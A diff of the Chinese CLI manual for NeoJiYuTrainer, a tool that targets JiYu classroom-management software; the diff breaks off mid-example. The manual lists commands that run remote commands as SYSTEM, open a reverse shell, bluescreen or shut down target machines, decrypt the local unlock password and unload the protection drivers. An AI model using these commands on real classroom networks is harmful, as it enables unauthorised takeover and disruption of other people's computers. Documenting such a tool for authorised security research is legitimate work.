@@ -1,33 +1,35 @@
-# CLI 模式使用说明
+# CLI 使用说明
 
-[返回首页](../../README.md) 丨 [CLI 示例](CliExamples.md) 丨 [GUI 模式使用说明](Gui.md) 丨 [GUI 设置与调试](GuiSettings.md)
+[返回首页](../../README.md) 丨 [GUI 使用说明](Gui.md) 丨 [使用示例](#使用示例)
 
-发布提供两种形态、每种含正常版与调试版，共四个 EXE：完整版（同时含 GUI 与 CLI；无参数打开 GUI，带参数进入 CLI）名为 `NeoJiYuTrainer-v<显示版本>.exe` / `NeoJiYuTrainer-v<显示版本>_debug.exe`；纯 CLI 版名为 `NeoJiYuTrainer_Cli-v<显示版本>.exe` / `NeoJiYuTrainer_Cli-v<显示版本>_debug.exe`，使用控制台子系统、不包含 Qt/界面，无参数时显示帮助。正式版另提供对应的四个固定名文件（如 `NeoJiYuTrainer_Cli.exe`、调试版 `NeoJiYuTrainer_Cli_debug.exe`）。调试版代码相同，默认记录 `DEBUG` 日志。使用本页命令时完整版与纯 CLI 版均可；纯 CLI 版不依赖 PySide6。
+完整版 `NeoJiYuTrainer-v<显示版本>.exe` 和纯 CLI 版 `NeoJiYuTrainer_Cli-v<显示版本>.exe` 均支持本文命令。无参数时，前者打开 GUI，后者显示帮助。纯 CLI 版无需界面组件。
 
-> 仅用于已获授权的教学环境测试与安全研究。命令模式不显示使用须知；图形界面首次启动会要求确认声明，见 [GUI 模式使用说明](Gui.md#快速开始)。
+正式版另有固定文件名 `NeoJiYuTrainer.exe`、`NeoJiYuTrainer_Cli.exe`。调试版带 `_debug`，默认记录 `DEBUG` 日志。
+
+> 仅用于已获授权的教学环境测试与安全研究。CLI 不显示须知，GUI 首次启动需确认[使用须知](Gui.md#快速开始)。
 
 ## 运行环境与终端
 
-- 支持 Windows 10/11；EXE 已包含运行时。源码运行 `python -m NeoJiYuTrainer ...` 需 Python 3.14，命令行路径不使用 PySide6。
-- 程序默认普通权限；需要管理员权限的操作（结束受保护学生端等）会失败并提示提权。启动时会尝试启用调试与关机特权，失败不阻止命令执行。
-- 完整版为窗口化程序：双击无参数只开 GUI，不创建控制台窗口；在终端带参数运行时程序把输出写回当前终端，暂时接管标准流但不独占控制台，因此提示符会立即返回。需要等待命令结束时使用 `start /wait NeoJiYuTrainer-v<显示版本>.exe ...`；输出重定向与管道仍有效。纯 CLI 版为控制台程序，在终端直接运行并等待命令结束。
-- PowerShell 需加 `.\` 前缀（或使用绝对路径）；cmd 可直接写文件名。EXE 首次启动会解压单文件运行时，可能需要数秒。
+- 支持 Windows 10/11。EXE 自带运行环境，源码命令 `python -m NeoJiYuTrainer ...` 需 [Python 3.14](../Dev/Contributing.md#开发环境)。
+- 默认用普通权限，权限不足时会提示。
+- 完整版带参数进入 CLI，支持重定向和管道，提示符立即返回。cmd 中用 `start /wait NeoJiYuTrainer.exe ...` 等待结束。纯 CLI 版默认等待。
+- PowerShell 用 `.\` 前缀或绝对路径，cmd 可直接写文件名。EXE 初次启动可能多等几秒。
+
+示例请换成实际文件名和已获授权的目标地址。
 
 ```powershell
-.\NeoJiYuTrainer-v<显示版本>.exe -h
-.\NeoJiYuTrainer-v<显示版本>.exe --version
-.\NeoJiYuTrainer-v<显示版本>.exe remote message -ip 10.49.151.29 -msg "Hello"
+.\NeoJiYuTrainer.exe -h
+.\NeoJiYuTrainer.exe --version
+.\NeoJiYuTrainer.exe remote message -ip 10.49.151.29 -msg "Hello"
 ```
-
-版本号格式与发布通道见[版本规范](../Dev/Versioning.md)。示例中的 `10.49.151.29` 为占位地址，运行前请替换。
 
 ## 命令总表
 
-格式为 `<分组> <子命令> <该页参数>`；`-ip` 只有面向远端目标的子命令才需要，默认 UDP 端口 `4705`。记住分组即可用 `<分组> -h` 与 `<子命令> -h` 查看当前帮助。
+格式为 `程序 分组 子命令 参数`。
 
 | 子命令 | 对应页面 | 说明 |
 | --- | --- | --- |
-| `remote message` | 文本消息 | 发送文本：`-msg` 或 `--msg-file` 二选一，`-l`/`-t` 控制轮次与间隔 |
+| `remote message` | 文本消息 | 发送文字，支持文件输入 |
 | `remote command` | 远程命令 | 让目标执行一条命令（`-c`），以 SYSTEM 身份运行，输出不回传 |
 | `remote file` | 文件传送 | 传送文件或文件夹到目标桌面（`--file`） |
 | `remote device` | 设备操作 | `--reboot` / `--shutdown` / `--logoff` / `--bluescreen` 四选一 |
@@ -35,25 +37,25 @@
 | `remote scan` | 局域网扫描 | 扫描同网段在线主机的 IP 与 MAC |
 | `classroom student` | 启停学生端 | 查看、启动或结束本机极域学生端，管理 4705 端口 |
 | `classroom guard` | 课堂防护 | 启动/停止/查看防护，调整策略位 |
-| `classroom window` | 课堂窗口 | 查看/保存自动修复、扫描间隔、置顶与全屏处理配置，切换假全屏 |
-| `classroom password` | 破解密码 | 读取本机极域解锁/安装密码 |
-| `names list / add / update / remove / resolve` | 设备备注 | 管理备注名；`-ip` 也可直接写备注名 |
-| `logs tail / export / clear / delete` | 运行日志 | 查看、导出、清空或按条件删除日志 |
-| `settings show / set / appearance / hotkey / log-level / clear-data / uninstall` | 设置 | 查看修改配置、外观、快捷键、日志等级与本地数据 |
-| `debug <命令>` | 调试 | 复刻上游调试控制台命令，见[调试](#debug调试) |
+| `classroom window` | 课堂窗口 | 窗口配置与假全屏 |
+| `classroom password` | 破解密码 | 读取本机极域解锁/卸载密码 |
+| `names list / add / update / remove / resolve` | 设备备注 | 设备名称与地址 |
+| `logs tail / export / clear / delete` | 运行日志 | 查看、导出或清理日志 |
+| `settings show / set / appearance / hotkey / log-level / clear-data / uninstall` | 设置 | 配置与本地数据 |
+| `debug <命令>` | 调试 | [本机维护命令](#debug调试) |
 
 ### 通用参数
 
 | 参数 | 说明 |
 | --- | --- |
-| `-h` / `--help` | 显示当前层级的帮助并退出；只查看帮助不创建数据目录、不写日志 |
-| `-V` / `--version` | 仅在根级使用，输出版本号并退出；正式版形如 `0.1.0`，测试版末尾带 7 位提交哈希 |
-| `-ip ADDRESS` | 目标地址，支持单个 IPv4、末段范围（`1-10`）与 `/24` 网段；也可以是设备备注名；范围右端只写末段数字 |
-| `-p PORT` | 目标 UDP 端口，默认 `4705`；仅支持连接参数的子命令可用 |
+| `-h` / `--help` | 放在程序、分组或子命令后，显示用法并退出，不创建数据目录或日志 |
+| `-V` / `--version` | 查看版本后退出，仅根级可用 |
+| `-ip ADDRESS` | 单个 IPv4、末段范围、`/24` 网段或设备备注名 |
+| `-p PORT` | 目标 UDP 端口，默认 `4705`，仅支持连接参数的子命令可用 |
 
-地址格式示例：`-ip 10.49.151.29` 只发一台；`-ip 10.49.151.1-10` 覆盖 `10.49.151.1` 到 `10.49.151.10`；`-ip 10.49.151.0/24` 覆盖 `1–254`。不支持其他 CIDR 前缀。
+地址可写为 `-ip 10.49.151.29`（单台）、`-ip 10.49.151.1-10`（末段 1 至 10）或 `-ip 10.49.151.0/24`（末段 1 至 254）。仅支持 `/24` 网段，范围右端只写末段数字。
 
-`remote message`、`remote command`、`remote device` 与 `remote file` 的 `-ip` 为末段范围或 `/24` 时，发送前会先通过 ARP 扫描筛出范围内在线主机，只向在线主机发送或传送；范围内没有在线主机时直接报错。单个地址不扫描。
+`remote message`、`remote command`、`remote device` 和 `remote file` 使用范围或 `/24` 目标时，会先筛出范围内在线设备再执行，全部离线会直接报错。单个地址跳过预扫描。
 
 ## 分组参数参考
 
@@ -61,42 +63,42 @@
 
 | 参数 | 默认 | 说明 |
 | --- | --- | --- |
-| `-msg TEXT` | 无 | 发送文本，保留多行与换行；超长自动分条 |
-| `--msg-file PATH` | 无 | 从 UTF-8 文件读取消息；`-` 表示标准输入；与 `-msg` 互斥 |
-| `-l N` | `1` | 发送轮数；每轮遍历全部目标 |
-| `-t N` | `22` | 相邻两轮之间的等待秒数（可小数，如 `0.5`），仅多轮时生效 |
+| `-msg TEXT` | 无 | 发送文本，保留换行 |
+| `--msg-file PATH` | 无 | 读取 UTF-8 文件，`-` 表示标准输入。与 `-msg` 二选一 |
+| `-l N` | `1` | 发送轮数 |
+| `-t N` | `22` | 轮间秒数，可用小数（如 `0.5`） |
 
-每条报文正文上限约 448 个 UTF-16 单元；超过时拆成多条独立报文并逐条发送，不保证目标端合并、按顺序显示或收到回执。空白消息不发送；文本不支持内嵌 NUL。
+单条上限约 448 个 UTF-16 单元，中英文通常占 1 个，部分字符占 2 个，换行计入。超长会分条，无回执，合并和顺序以接收端为准。空白消息不发送，正文不能含空字符（NUL）。
 
 ### remote command（远程命令）
 
 | 参数 | 默认 | 说明 |
 | --- | --- | --- |
-| `-c TEXT` | 无 | 待执行命令；正文不进报文，长度不受报文容量限制 |
+| `-c TEXT` | 无 | 待执行命令，支持长命令 |
 | `-l N` | `1` | 发送轮数 |
 | `-t N` | `22` | 轮次间隔秒数（可小数） |
 
-命令正文由本机临时 HTTP 服务托管的脚本下发，目标通过一次性计划任务以 `NT AUTHORITY\SYSTEM` 身份执行；因此目标需允许执行远程命令、学生端以管理员或 SYSTEM 运行，并能访问发送端 IP 与临时端口。多个目标同时取回脚本时，临时 HTTP 服务按客户端连接单独开线程并发响应，不会逐个排队。输出不回传，需要交互请用 `remote shell`。
+命令以系统权限（SYSTEM）执行，长度不受单条消息容量限制。目标需允许远程命令，学生端需以管理员或 SYSTEM 身份运行，并能访问发送端 IP 和临时端口。多个目标可同时获取命令，输出不回传，需要交互时使用 `remote shell`。
 
 ### remote file（文件传送）
 
 | 参数 | 默认 | 说明 |
 | --- | --- | --- |
-| `--file PATH [PATH ...]` | 无 | 传送一个或多个文件、文件夹到目标桌面；文件夹按原结构递归，重复路径只保留一次 |
-| `--file-ip ADDRESS` | 自动检测 | 写入下载命令的本机 IPv4；多网卡或检测异常时手动指定 |
-| `--file-timeout SECONDS` | `120` | 等待每个目标下载完成的秒数，须大于 0 |
+| `--file PATH [PATH ...]` | 无 | 传送一个或多个文件、文件夹到目标桌面，文件夹按原结构递归，重复路径只保留一次 |
+| `--file-ip ADDRESS` | 自动检测 | 写入下载命令的本机 IPv4，多网卡或检测异常时手动指定 |
+| `--file-timeout SECONDS` | `120` | 目标开始下载后等待其完成的秒数，须大于 0 |
 
-目标通过系统自带 `curl.exe` 主动下载，无需开放入站端口，但需能执行远程命令并访问发送端 IP 与临时 TCP 端口。多目标并发传送（默认最多 64 个目标同时进行），单个目标失败后继续其余目标；目标为末段范围或 `/24` 时先通过 ARP 扫描筛出范围内在线主机，只向在线主机传送，范围内没有在线主机时直接报错；文件与文件夹路径不存在或空文件夹会直接报错。
+目标通过系统自带的 `curl.exe` 下载到当前用户桌面，目标端无需开放入站端口，但需允许远程命令，并能访问发送端 IP 和临时 TCP 端口；发送端防火墙需允许本程序入站。默认最多同时向 64 个目标传送，单台失败后继续处理其他目标，目标无响应时约 5 秒快速失败，取消或超时后关闭临时服务。路径不存在或文件夹为空时直接报错。
 
 ### remote device（设备操作）
 
 | 参数 | 默认 | 说明 |
 | --- | --- | --- |
-| `--reboot` / `--shutdown` / `--logoff` / `--bluescreen` | 无 | 四种动作互斥，必须选一个；重启与关机发固定报文，注销与蓝屏走远程命令通道 |
+| `--reboot` / `--shutdown` / `--logoff` / `--bluescreen` | 无 | 四种动作每次选一个，注销与蓝屏需要远程命令可用 |
 | `-l N` | `1` | 发送轮数 |
 | `-t N` | `22` | 轮次间隔秒数（可小数） |
 
-`--logoff` 执行 `shutdown /l`；`--bluescreen` 通过远程命令启用关机特权并触发硬错误，脚本由本机临时 HTTP 服务托管，多个目标可同时连接取回（每个连接单独线程响应）；命令发出后等待目标取回脚本的时间随目标数在 15–90 秒之间（目标数超过 15 后每秒递增，90 秒封顶）。蓝屏依赖远程命令可用，验证请使用可弃用目标，不要在本机或在用设备上尝试。
+重启和关机没有倒计时或额外提示。`--logoff` 会注销当前登录用户，注销与蓝屏需要远程命令可用。蓝屏命令支持多个目标同时获取，发送后等待 15–90 秒，超过 15 个目标时，每增加一个目标多等 1 秒，最多 90 秒。执行前保存目标数据，蓝屏验证请使用可弃用测试设备。
 
 ### remote shell（反弹终端）
 
@@ -106,69 +108,73 @@
 | `--retry-command N` | `1` | 连接命令最多下发次数，UDP 丢包时可重试 |
 | `--retry-interval SECONDS` | `2` | 两次重发连接命令的间隔秒数 |
 
-子命令在本机随机空闲端口启动 TCP 会话与启动脚本 HTTP 服务，自动按目标地址挑选出口网卡；连接后逐条输入命令，`exit` 或 `quit` 结束并断开。通过管道或重定向提供输入时，输入结束（EOF）不会立刻断开，而是继续显示目标输出，直到目标断开或按 Ctrl+C 结束。**一次只能连接一个目标**，多目标会报错；窗口化 EXE 拿不到标准输入时只显示目标输出。目标需能访问本机 IP 与临时端口。
+程序在本机随机空闲端口等待连接，自动按目标地址选择网卡，并向目标发送连接命令。目标需允许远程命令，且能访问本机 IP 和临时端口。连接后逐条输入命令，`exit` 或 `quit` 结束会话。
+
+通过管道或重定向提供输入时，输入结束（EOF）后仍会显示目标输出，直到目标断开或按 Ctrl+C 结束。**一次只能连接一个目标**，多目标会报错。完整版 EXE 无法取得标准输入时只显示目标输出，目标重复连接时会替换旧连接。
 
 ### remote scan（局域网扫描）
 
 | 参数 | 默认 | 说明 |
 | --- | --- | --- |
-| `--start ADDRESS` | 按 `-ip` 目标或本机地址推导 | 起始地址，例如 `192.168.1.1`；不写时按目标（无 `-ip` 则本机）所属 `/24` 补全前三段、末段从 1 开始 |
-| `--end ADDRESS` | 同范围末段 254 | 结束地址；与起始地址前三段必须相同 |
+| `--start ADDRESS` | 按 `-ip` 目标或本机地址推导 | 起始地址，例如 `192.168.1.1`，不写时按目标（无 `-ip` 则本机）所属 `/24` 补全前三段、末段从 1 开始 |
+| `--end ADDRESS` | 同范围末段 254 | 结束地址，与起始地址前三段必须相同 |
 | `-ip ADDRESS` | 无 | 目标地址或备注名，用于推导扫描网段（配合起止地址时按显式范围） |
 
-扫描基于 ARP（UDP 触发系统 ARP 解析并读取 ARP 缓存，原生库不可用时回退同步 SendARP），只能发现同一广播域、能通过二层回应的主机；跨路由或关闭 ARP 应答的主机不会出现。每台结果形如 `[+] 192.168.1.10 AA-BB-CC-DD-EE-FF`，末尾给出扫描总数与在线台数；只读查询，不改动目标。
+扫描使用 ARP，即向同网段设备查询网络地址，只能发现同一局域网内能响应 ARP 的设备。跨路由或关闭 ARP 应答的设备不会出现。结果形如 `[+] 192.168.1.10 AA-BB-CC-DD-EE-FF`，末尾显示扫描总数和在线台数，扫描会保留目标原有设置。
 
 ### classroom student（启停学生端）
 
 | 参数 | 默认 | 说明 |
 | --- | --- | --- |
 | 不带参数 | — | 按状态切换：存在可操作学生端时结束，否则启动 |
-| `--list` | 关 | 只列出进程号、进程名、占用端口与程序路径，不做改动 |
-| `--path` | 关 | 只查找并打印学生端主程序位置，不做改动 |
-| `--start` | 关 | 强制启动学生端；路径留空时自动查找 |
+| `--list` | 关 | 仅列出进程号、进程名、端口和路径 |
+| `--path` | 关 | 仅显示学生端程序路径 |
+| `--start` | 关 | 强制启动学生端，路径留空时自动查找 |
 | `--exe PATH` | 无 | 配合 `--start` 指定主程序完整路径 |
-| `--set-exe PATH` | 无 | 只保存学生端主程序路径，不启动也不结束 |
-| `--ports` | 关 | 只打印学生端在 `127.0.0.1` 上监听的端口 |
+| `--set-exe PATH` | 无 | 仅保存学生端程序路径 |
+| `--ports` | 关 | 仅显示学生端在 `127.0.0.1` 上的监听端口 |
 | `--pid PID` | 无 | 只结束指定进程，可重复 |
 | `--no-guardian` | 关 | 结束后不等待 2 秒复查，直接返回 |
 
-结束时若课堂防护已接管，交互终端会先询问是否爆破注入端；非交互环境（管道、脚本）不提问，默认允许爆破。普通权限可能无法结束学生端，需要时以管理员身份运行；原生结束被拒绝且目标仍在运行时，会尝试通过注入线程/APC 让目标自行退出，关键系统进程会被拒绝。
+课堂防护已接管学生端时，交互终端会先询问是否爆破注入端。通过管道或脚本执行时会直接允许该操作。权限不足时以管理员身份重试，常规结束失败后会尝试让目标自行退出，关键系统进程会被拒绝。结束后默认等待 2 秒，复查学生端是否被守护服务重新启动。
 
 ### classroom guard（课堂防护）
 
-前提：学生端正在运行，且本程序与学生端权限级别一致。动作参数互斥（一次只能一个）；不带动作参数时直接以 JSON 输出当前防护状态（`guard_flags` 等），不需要额外加 `--json`。`--start` 由常驻宿主执行注入，命令退出后防护继续运行，需要 `--stop` 停止。
+使用前确认学生端正在运行，且与本程序权限一致。每次只能选择一个动作参数，无动作参数时直接输出 JSON 状态，可供脚本读取。`--start` 命令结束后防护继续运行，使用 `--stop` 停止。
 
 | 参数 | 默认 | 说明 |
 | --- | --- | --- |
-| `--start` | — | 通过宿主启动课堂防护；若学生端刚启动尚未加载 `LibTDMaster.dll`，宿主会自动重试 |
-| `--stop` | — | 通过宿主停止防护钩子；DLL 映射保留到学生端退出，再次启用复用模块 |
-| `--status` | — | 查看学生端 PID、模块加载、心跳、钩子安装数、失败位与策略来源 |
-| `--boom` | — | 通知注入端走失联退出路径 |
+| `--start` | — | 启用课堂防护，学生端刚启动、尚未准备好时会自动重试 |
+| `--stop` | — | 停止课堂防护，学生端继续运行，可再次启用 |
+| `--status` | — | 查看学生端进程号、防护加载与连接状态、失败项目和策略来源 |
+| `--boom` | — | 触发防护失联处理 |
 | `--force-stop` | — | 强制卸载注入端 |
-| `--unlock-keyboard` | — | 让注入端调用 LibTDMaster 解锁被锁定的键盘与鼠标 |
+| `--unlock-keyboard` | — | 解锁被锁定的键盘和鼠标 |
 | `--unload-netfilter` | — | 停止并删除极域网络过滤驱动 `TDNetFilter` |
 | `--flags MASK` | 已保存值 | 直接指定防护位掩码 |
 | `--allow-monitor on/off`、`--allow-control on/off` | 不改 | 允许屏幕监视（位 1 取反）、允许输入控制（位 2 取反） |
 | `--block-close on/off`、`--block-terminate on/off` | 不改 | 阻止关闭学生端窗口（位 4）、阻止结束学生端进程（位 8） |
-| `--monitor-run on/off` | 不改 | 是否监控极域运行进程；`off` 等价 AllowAllRunOp 全部放行 |
-| `--band-all on/off` | 不改 | 是否全局静默拒绝运行操作（BandAllRunOp） |
-| `--auto-repair on/off` | 不改 | 是否自动修复课堂窗口；`off` 时宿主停止窗口扫描 |
-| `--hide-window on/off` | 不改 | 是否隐藏注入端状态窗口 |
+| `--monitor-run on/off` | 不改 | 是否监控极域的运行程序操作，`off` 时全部放行 |
+| `--band-all on/off` | 不改 | 是否直接拒绝全部运行程序操作 |
+| `--auto-repair on/off` | 不改 | 是否自动修复课堂窗口，`off` 时停止扫描 |
+| `--hide-window on/off` | 不改 | 是否隐藏学生端防护状态窗口 |
 | `--json` | 关 | 以 JSON 输出结果 |
 
 ### classroom window（课堂窗口）
 
 | 参数 | 默认 | 说明 |
 | --- | --- | --- |
-| 无修改选项 | — | 显示当前课堂窗口配置（自动修复、扫描间隔、置顶、全屏处理） |
-| `--auto-repair on/off` | 不改 | 是否自动修复课堂窗口；`off` 时宿主把窗口扫描间隔写为 0 并停止扫描 |
-| `--interval SECONDS` | 不改 | 窗口扫描间隔，整数秒，范围 1–10；越界直接报错且不保存 |
-| `--allow-top on/off` | 不改 | 是否允许广播窗口置顶 |
-| `--include-fullscreen on/off` | 不改 | 是否把铺满屏幕的其它窗口也按广播窗口处理 |
-| `--fake-full` | 关 | 翻转宿主当前的假全屏开关；不能与上面四个配置选项同时使用 |
+| 无修改选项 | — | 显示当前窗口设置 |
+| `--auto-repair on/off` | 不改 | 自动修复课堂窗口，`off` 停止扫描 |
+| `--interval SECONDS` | 不改 | 扫描间隔为 1–10 秒，须为整数。越界报错且不保存 |
+| `--allow-top on/off` | 不改 | 允许广播窗口置顶 |
+| `--include-fullscreen on/off` | 不改 | 将其他全屏窗口按广播窗口处理 |
+| `--fake-full` | 关 | 切换假全屏，不可同时修改窗口设置 |
 | `--json` | 关 | 以 JSON 输出当前配置或假全屏结果 |
 
-配置项保存到 `Data/NeoJiYuTrainer.ini` 的 `[JTSettings]` 段；宿主正在运行时立即重读并更新窗口扫描间隔，未运行时在下次启动时读取。`--fake-full` 由常驻宿主判断锁屏/锁键状态，宿主未运行或极域未锁屏时切换失败并返回非零退出码。窗口的自动修复本身始终由 GUI 宿主常驻执行，命令行只读写配置与切换假全屏。
+窗口设置保存到 `Data/NeoJiYuTrainer.ini`，新启动的课堂助手会立即读取；如果 GUI 的常驻课堂助手已在运行，命令行进程写入的设置不会立刻通知它，重启程序或由界面修改后生效。持续修复需保持 GUI 的课堂助手运行。
+
+`--fake-full` 需要负责该学生端的课堂助手正在运行，且极域已锁屏或锁键；一次性命令行进程通常取不到锁屏状态，条件不满足时返回非零退出码。
 
 ### classroom password（破解密码）
 
@@ -176,65 +182,72 @@
 | --- | --- | --- |
 | `--force-knock` | 关 | 跳过明文，强制按 Knock1 解密 |
 
-默认先读取本机注册表中的明文密码；读取到 `Passwd[...]` 形式时按 Knock1 解密并取后半段。仅在本机读取与显示。
+默认先读取本机保存的明文密码，遇到加密保存的内容时自动解码。结果仅在本机显示。
 
 ### names（设备备注）
 
 | 子命令 | 参数 | 说明 |
 | --- | --- | --- |
-| `names list` | `--json` | 列出全部备注名与地址 |
-| `names add` | `备注名 地址` | 新增备注；地址支持单地址、末段范围与 `/24` |
+| `names list` | `--json` | 列出备注 |
+| `names add` | `备注名 地址` | 新增备注，地址为单个 IPv4、末段范围或 `/24` |
 | `names update` | `原名 新名 新地址` | 修改备注 |
 | `names remove` | `备注名` | 删除备注 |
-| `names resolve` | `备注名或地址` | 打印解析后的地址 |
+| `names resolve` | `备注名或地址` | 显示实际地址 |
 
-备注名不区分大小写、不能为空或纯 IP；同一名称只能对应一个地址或范围。
+备注名不区分大小写，须唯一、非空且不能是 IP。
 
 ### logs（运行日志）
 
 | 参数 | 默认 | 说明 |
 | --- | --- | --- |
-| `-n N` | `50` | `logs tail` 显示末尾多少行 |
-| `--source runtime/cli` | `runtime` | 读取 `Runtime.log`（界面）或 `Cli.log`（命令行） |
+| `-n N` | `50` | `logs tail` 显示末尾 N 行 |
+| `--source runtime/cli` | `runtime` | `Runtime.log`（界面）或 `Cli.log`（命令行） |
 | `--level LEVEL` | 全部 | `DEBUG` / `INFO` / `WARNING` / `ERROR` |
-| `--category NAME` | 全部 | 按功能分类过滤，例如 `重放攻击`、`课堂防护` |
+| `--category NAME` | 全部 | 功能分类，如 `重放攻击`、`课堂防护` |
 | `--grep TEXT` | 无 | 关键词过滤 |
-| `--file PATH` | 必填 | `logs export` 导出目标文件 |
-| `--yes` | 关 | `logs clear` / `logs delete` 的确认开关 |
+| `--file PATH` | 必填 | `logs export` 路径 |
+| `--yes` | 关 | `logs clear` 和 `logs delete` 的必填确认项 |
 
-清空与删除不可撤销，必须加 `--yes`；`logs delete` 还要求至少提供 `--level`、`--category`、`--grep` 之一，避免误删全部记录；清空全部请用 `logs clear --yes`。日志位置、等级与轮转规则见 [GUI 设置与数据](GuiSettings.md#运行日志)。
+清空或删除后只能从备份恢复。`logs delete` 至少指定一项 `--level`、`--category` 或 `--grep`。文件位置与保留规则见[运行日志](Gui.md#运行日志)。
 
 ### settings（设置）
 
 | 参数 | 默认 | 说明 |
 | --- | --- | --- |
 | `--json` | 关 | `settings show` 以 JSON 输出 |
-| `settings set KEY VALUE` | — | 只接受已知的 `core` 配置键，先执行 `settings show` 查看可用键名；`gui/*` 字段不能直接设置，请用下方专用子命令。课堂键（`core/classroom/*`）走课堂服务并同步宿主派生键 |
+| `settings set KEY VALUE` | — | 从 `settings show` 的 `core` 配置选键名。`gui/*` 用专用子命令 |
 | `settings set --kill-mode terminate/nt` | 不改 | 结束进程方式 |
-| `settings set --inject-mode auto/remote/nt/apc` | 不改 | Python 连接已注入防护后调用导出时使用的线程方式；宿主注入本身不受影响 |
-| `settings set --auto-guard/--disable-watchdog/--auto-force-kill/--user-self-protect on/off` | 不改 | 对应高级配置与调试开关；`--user-self-protect` 开启用户态自保护与看门狗 |
-| `settings appearance --accent system/blue/orange` | 不改 | 主题色；GUI 下次启动生效 |
-| `settings appearance --material mica/acrylic/solid` | 不改 | 窗口材质；GUI 下次启动生效 |
+| `settings set --inject-mode auto/remote/nt/apc` | 不改 | 连接已有防护会话时的调用方式，学生端防护的首次加载方式保持固定 |
+| `settings set --auto-guard/--disable-watchdog/--auto-force-kill/--user-self-protect on/off` | 不改 | 对应高级配置与调试开关，`--user-self-protect` 开启用户态自保护与看门狗 |
+| `settings appearance --accent system/blue/orange` | 不改 | 主题色 |
+| `settings appearance --material mica/acrylic/solid` | 不改 | 窗口材质 |
 | `settings appearance --close-behavior tray/quit` | 不改 | 关闭窗口行为 |
 | `settings appearance --top-most on/off` | 不改 | 主窗口置顶 |
-| `settings hotkey --show-hide TEXT` / `--fake-full TEXT` | 不改 | 设置或清空（留空字符串）两个全局热键；GUI 下次启动生效 |
-| `settings log-level LEVEL` | 不改 | GUI 运行日志等级；GUI 下次启动生效 |
+| `settings hotkey --show-hide TEXT` / `--fake-full TEXT` | 不改 | 设置全局热键，传空字符串禁用 |
+| `settings log-level LEVEL` | 不改 | GUI 日志等级 |
 | `settings clear-data --yes` / `settings uninstall --yes` | 关 | 删除本地数据或卸载软件的确认开关 |
 
-`settings clear-data --yes` 删除 `Data/` 目录（备注、设置、日志），不可撤销。`settings uninstall --yes` 停止课堂防护，仅在 EXE 运行时于命令退出后删除 EXE，源码运行不删除，`Data/` 始终保留。GUI 同时运行时执行这些命令是安全的，保存时会在跨进程锁内重读并只合并本次改动的键。配置文件位置与编码见[运行数据](GuiSettings.md#运行数据)。
+主题色、窗口材质、快捷键和日志等级在 GUI 下次启动时生效。
+
+| 命令 | 前提条件 | 可能影响 | 怎么恢复 |
+| --- | --- | --- | --- |
+| `settings clear-data --yes` | 先备份设置、备注和日志 | 删除 `Data/`，恢复默认设置 | 只能从备份恢复 |
+| `settings uninstall --yes` | 确认停止课堂防护并退出 | 仅删除当前 EXE，保留 `Data/`。源码运行保留解释器 | 重新下载 EXE |
+
+GUI 与 CLI 共用配置，见[运行数据](Gui.md#运行数据)。
 
 ### debug（调试）
 
-复刻上游调试控制台命令集，所有命令在本机执行；`attack`、`config`、`hide` 需要图形界面，命令行会提示改用界面。`ssss` / `sssr`（内核关机/重启）以及随本项目内核驱动移除的 `unloaddrv` / `floaddrv`、`kill` 的强制/内核选项不提供。
+调试命令在本机执行，运行前请核对操作。标有“需要图形界面”的命令在 CLI 中会提示改用 GUI。
 
 | 子命令 | 作用 |
 | --- | --- |
-| `debug help [命令]` | 列出全部调试命令；带命令名时只显示该命令的用法与说明，未知命令返回非零退出码 |
+| `debug help [命令]` | 列出命令或查看指定命令的用法，未知命令返回非零退出码 |
 | `debug killst` / `rerunst` | 结束 / 重新运行极域学生端 |
-| `debug kill <pid>` | 结束指定进程；拒绝关键系统进程，原生结束被拒绝时尝试注入线程/APC 退出兜底 |
+| `debug kill <pid>` | 结束指定进程，常规方式失败后尝试让目标自行退出，关键系统进程会被拒绝 |
 | `debug findps <进程名>` | 按进程名查找 PID |
-| `debug ss` / `ckend` / `uj` | 通知注入端爆破 / 分离本程序与极域（撤掉钩子，DLL 映射保留）/ 爆破并强制卸载 |
-| `debug ukt` | 让注入端调用 LibTDMaster 解锁被锁定的键盘与鼠标 |
+| `debug ss` / `ckend` / `uj` | 爆破注入端 / 分离本程序与极域 / 爆破并强制卸载防护 |
+| `debug ukt` | 解锁被锁定的键盘和鼠标 |
 | `debug sss` / `ssr` | 立即关机 / 重启（先尝试停止防护） |
 | `debug sst <秒>`、`debug sst --cancel` | 定时关机 / 取消 |
 | `debug fuljydrv` | 停止并删除极域保护驱动 `TDFileFilter` |
@@ -246,22 +259,228 @@
 
 ## 行为与限制
 
-- 每条分组子命令只执行一种操作；`remote shell` 一次只能连接一个目标；`remote device` 四个动作互斥，必须选一个。需要多项操作时分别执行并等待前一项完成。
-- `-l` 指定轮数、`-t` 指定相邻两轮之间的等待秒数（不在目标之间等待）；仅 `remote message`、`remote command`、`remote device` 支持多轮。
-- 文本超长会拆成独立报文；不提供接收端重组、回执或重传，不能保证合并、全部按序显示或确认送达。“已送达/成功”只表示网络未拒绝且目标在线，不代表学生端执行了命令。
-- `remote command` 不把目标输出传回终端；需要实时输出与交互请用 `remote shell`。
-- 默认通信为 UDP，目标端口默认 4705；`-ip` 解析为备注名时实际发送与显示使用解析后的地址。
+- 等当前命令结束再执行下一条。
+- 仅文本消息、远程命令和设备操作可用 `-l` 设轮数、`-t` 设轮间等待秒数（可用小数）。每轮覆盖全部目标，最后一轮无需等待。
+- “已送达/成功”表示网络未拒绝发送且目标在线，执行结果以目标端为准。
+- 使用设备备注时，显示并使用备注对应的地址。
+
+## 使用示例
+
+在 EXE 所在目录打开 PowerShell。
+
+### 文本消息
+
+```powershell
+.\NeoJiYuTrainer.exe remote message -ip 10.49.151.29 -msg "Hello"
+```
+
+#### 发送多行文本
+
+多行字符串保留换行、空行和缩进。直接写 `\n` 不会换行。
+
+```powershell
+$message = @'
+第一行通知
+第二行通知
+
+第四行通知
+'@
+.\NeoJiYuTrainer.exe remote message -ip 10.49.151.29 -msg $message
+```
+
+#### 从文件或标准输入读取长文本
+
+```powershell
+.\NeoJiYuTrainer.exe remote message -ip 10.49.151.29 --msg-file "notice.txt"
+Get-Content -Raw "notice.txt" -Encoding UTF8 | .\NeoJiYuTrainer.exe remote message -ip 10.49.151.29 --msg-file -
+```
+
+UTF-8 文件可带 BOM。见[文本消息限制](#remote-message文本消息)。
+
+#### 指定端口、轮次与间隔
+
+```powershell
+.\NeoJiYuTrainer.exe remote message -ip 10.49.151.29 -p 4705 -msg "Test message"
+.\NeoJiYuTrainer.exe remote message -ip 10.49.151.29 -msg "Test message" -l 3 -t 10
+```
+
+### 远程命令
+
+```powershell
